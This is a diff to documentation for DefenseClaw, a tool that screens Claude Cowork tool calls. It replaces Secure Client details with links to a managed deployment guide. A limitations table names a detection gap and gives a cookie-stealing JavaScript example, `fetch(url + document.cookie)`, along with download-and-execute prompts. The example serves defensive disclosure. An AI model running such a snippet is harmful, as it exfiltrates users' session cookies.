@@ -23,7 +23,7 @@ These parts of Cowork support are Preview: they are available but may change.
 
 ## Platform support
 
-- **macOS and Windows:** per-user setup, managed standalone and Secure Client.
+- **macOS and Windows:** per-user and managed setup.
 - **Linux:** Preview, as above.
 
 ## How Cowork runs
@@ -54,7 +54,7 @@ Cowork runs ten hook events. DefenseClaw registers all ten for the plugin route.
 - **Mode.** In observe mode DefenseClaw records what it would block and lets the call run. In action mode a policy hit is blocked. The mode is the Claude Code connector's.
 - **Same analysis as Claude Code.** On per-user and managed standalone installs, a Cowork shell command gets the rule packs and judge of Claude Code `Bash`, and a Cowork tool call gets the same action, severity and findings as the same call sent as `Bash` or `WebFetch`.
 - **Ask.** A confirm verdict shows Cowork's own permission card; see [Approval prompts](#approval-prompts).
-- **Outage.** Secure Client lets a call run when a check cannot complete. Other profiles follow the Claude Code connector's fail mode ([gateway outage table](/docs/connectors/capability-matrix#gateway-outage)).
+- **Outage.** Check the Claude Code connector's [gateway outage behavior](/docs/connectors/capability-matrix#gateway-outage) and the [managed deployment guide](/docs/enterprise/secure-client#claude-cowork) for your deployment.
 
 ## Approval prompts
 
@@ -71,7 +71,7 @@ DefenseClaw records the verdict, not who answered the card. A `PostToolUse` row 
 
 ## Choose a route
 
-| | Per user (open source) | Managed computer (enterprise standalone) | [Secure Client](/docs/enterprise/secure-client#claude-cowork) |
+| | Per user (open source) | Managed computer (enterprise standalone) | [Other managed deployments](/docs/enterprise/secure-client#claude-cowork) |
 | --- | --- | --- | --- |
 | How Cowork reaches DefenseClaw | A DefenseClaw plugin that the user uploads to their Claude account | The Claude Code machine policy drop-in that DefenseClaw already writes | Claude Code machine policy for local sessions on macOS and Windows |
 | Who sets it up | The user, with `defenseclaw setup cowork` | The administrator. There is nothing to configure for Cowork itself | The administrator enables the Claude Code connector |
@@ -172,9 +172,7 @@ All three leave the plugin in your Claude account. Only you can remove it.
 
 ## Cowork tools
 
-Cisco AI Defense inspects the prompts and tool calls that reach a Secure Client
-endpoint hook. It inspects the built-in workspace shell as `Bash`, the built-in
-workspace fetch as `WebFetch` and other tools under their original names.
+For Cisco AI Defense behavior, see the [managed deployment guide](/docs/enterprise/secure-client#claude-cowork).
 
 The local rule packs and asset policies below apply to per-user and standalone
 installs. DefenseClaw maps a closed list of Cowork tool names, for engines
@@ -321,7 +319,7 @@ The hook route sees a tool call before it runs, not what happens inside the Cowo
 | Folders not read | Some Claude Desktop folders on Windows and Linux, such as the VM bundle and the Linux `~/.config/Claude-3p` folder, are not read yet. [AI Discovery](/docs/ai-discovery) lists them |
 | Detection gaps | No built-in rule flags JavaScript that exfiltrates data, such as `fetch(url + document.cookie)` in `javascript_tool`, or a download-and-execute instruction in a scheduled task prompt |
 | Secrets in tool results | A secret in a file Cowork reads, such as a key in a `.env` file, is detected and recorded after the read, not prevented, in action mode too. The model is told the rule, never the value. To prevent the read, block it at `PreToolUse` with a path rule: see [Secrets in tool results](/docs/connectors/claudecode#secrets-in-tool-results) |
-| Gateway outage | The hook follows the Claude Code connector's fail mode. On managed standalone that is closed by default. With the gateway service stopped, Cowork blocks the prompt with `enterprise_managed_gateway_not_running`. Secure Client lets the call run. See [Fail modes](/docs/reference/fail-modes) |
+| Gateway outage | The hook follows the Claude Code connector's fail mode. On managed standalone that is closed by default. With the gateway service stopped, Cowork blocks the prompt with `enterprise_managed_gateway_not_running`. See [Fail modes](/docs/reference/fail-modes) and the [managed deployment guide](/docs/enterprise/secure-client#claude-cowork) |
 | Notices | Claude Desktop does not show DefenseClaw's hook warnings or notices in its window, reply, tool details or a banner. See DefenseClaw's state with `defenseclaw status` or `defenseclaw doctor` (the gateway and the Cowork row), in the TUI, and in `~/.defenseclaw/logs/hook-failures.jsonl`. Outage behavior is in the [capability matrix](/docs/connectors/capability-matrix#gateway-outage) |
 
 ## See also
